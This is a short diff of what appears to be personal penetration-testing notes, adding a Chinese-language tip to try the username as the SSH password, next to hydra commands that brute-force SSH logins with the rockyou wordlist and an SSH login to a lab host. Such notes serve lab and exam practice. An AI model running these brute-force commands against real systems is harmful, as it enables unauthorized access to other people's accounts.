@@ -52,6 +52,8 @@ ssh -i id_rsa -p 2222 dave@192.168.50.201 -t "bash --noprofile"
 
 SSH brute force (weak password policy)
 ```
+Note：先试试用username作为password登陆ssh能否成功
+
 hydra -L user -P /usr/share/wordlists/rockyou.txt ssh://$IP -V 
 hydra -L user -P user ssh://$IP -V -u                  (check if user and password are same)
 hydra -L user -P user ssh://$IP -V 
